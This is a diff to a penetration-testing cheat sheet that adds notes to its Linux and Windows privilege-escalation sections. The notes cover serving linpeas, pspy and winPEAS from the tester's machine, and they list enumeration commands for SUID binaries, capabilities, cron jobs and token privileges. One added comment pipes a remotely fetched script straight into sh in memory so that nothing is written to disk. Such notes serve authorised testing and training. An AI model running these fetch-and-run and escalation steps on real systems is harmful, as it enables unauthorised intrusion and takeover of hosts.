@@ -612,19 +612,29 @@ grep -wi -f spn_users.txt group-membership.txt | grep -i 'admin\|vpn\|server'
 
 Linux privilege escalation
 ++++++++++++++++++++++++++++++++++++++++
-./linpeas.sh | tee linpeas.out            # automated
+# linpeas/pspy run ON THE TARGET — serve them from your box, pull them over the wire.
+# peass apt drops linpeas at /usr/share/peass/linpeas/linpeas.sh; pspy is a static
+# release binary (github.com/DominicBreuker/pspy). hethttp advertises the callback URL:
+#   hethttp /usr/share/peass/linpeas        # on your box; then on the target:
+#   curl <callback>/linpeas.sh | sh         # run from /dev/shm, nothing written to disk
+./linpeas.sh | tee linpeas.out            # automated — SUID/caps/cron/creds/kernel in one
 sudo -l                              # NOPASSWD / runnable binaries -> GTFOBins
 id; groups                           # interesting groups (docker, lxd, disk)
 find / -perm -4000 -type f 2>/dev/null     # SUID
 getcap -r / 2>/dev/null                    # capabilities
 cat /etc/crontab; ls -la /etc/cron.*       # writable cron jobs/scripts
+./pspy64                             # watch processes + cron fire WITHOUT root — catches the
+#                                    # root-run script `sudo -l` and the crontab files never show
 uname -a; cat /etc/os-release              # kernel -> known exploit?
 # GTFOBins = the lookup for any binary you can run as root / with a capability.
+# linpeas = the broad sweep; pspy = the thing a one-shot sweep misses (timed/triggered jobs).
 ////////////////////////////////////////
 
 
 Windows privilege escalation
 ++++++++++++++++++++++++++++++++++++++++
+# winPEAS ships beside linpeas (peass apt -> /usr/share/peass/winpeas/); serve it with
+# hethttp and pull it on the target, same as linpeas in the Linux fold above.
 .\winPEASany.exe                     # automated
 whoami /priv                         # SeImpersonate/SeAssignToken -> Potato
 whoami /groups
